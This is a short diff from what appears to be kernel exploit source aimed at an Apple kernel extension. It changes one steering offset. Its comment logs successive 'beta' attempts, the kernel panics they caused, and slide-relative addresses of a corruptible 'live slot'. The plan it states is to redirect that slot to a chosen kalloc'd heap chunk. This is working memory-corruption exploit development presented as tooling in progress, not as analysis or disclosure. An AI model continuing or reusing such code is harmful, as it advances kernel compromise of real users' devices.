@@ -112,7 +112,19 @@ static const uint16_t kSmearProbeWindows[] = {
 // (then steer to a valid kalloc'd chunk next), slide+0xb887558 = program-
 // side copy (kext walk). No other behavior changes.
 static const uint16_t kSmearSlotSteerQwords[] = {0x1e0, 0x1e8, 0x1f0};
-static const int64_t kSmearSlotSteerOffset = 0x1000;  // base-relative
+// beta61: the steer target moves from base+0x1000 to base+0x060. Beta59/60
+// both HUNG on the first steer write (reply starved 30 s, panic 181756 /
+// 182533, victim still x8=slide+0xb887558): base+0x1000 is OUTSIDE the
+// SMEAR window (ends +0xa00) and x9=base+0x1000 appears in EVERY panic
+// (58/59/60) including beta58's, where no steer was ever written -- it is
+// the engine's own bind target. A steer to base+0x1000 makes the engine's
+// bind chase an out-of-window pointer and starve the reply; beta57's
+// same-value baseline write never did. base+0x060 is IN-window static:
+// the steer lands without a bind overrun, and the panic victim still
+// answers -- slide+0xb887360 = LIVE slot (steerable -> aim it at a valid
+// kalloc'd chunk next); slide+0xb887558 = load-time program-side copy
+// (kext table walk).
+static const int64_t kSmearSlotSteerOffset = 0x060;  // base-relative
 
 // beta60 -- warm-then-steer, with hang-naming emits. The bomb (panics
 // 180724/181403/181756: kfree or aperture, victim x8=slide+0xb887558,
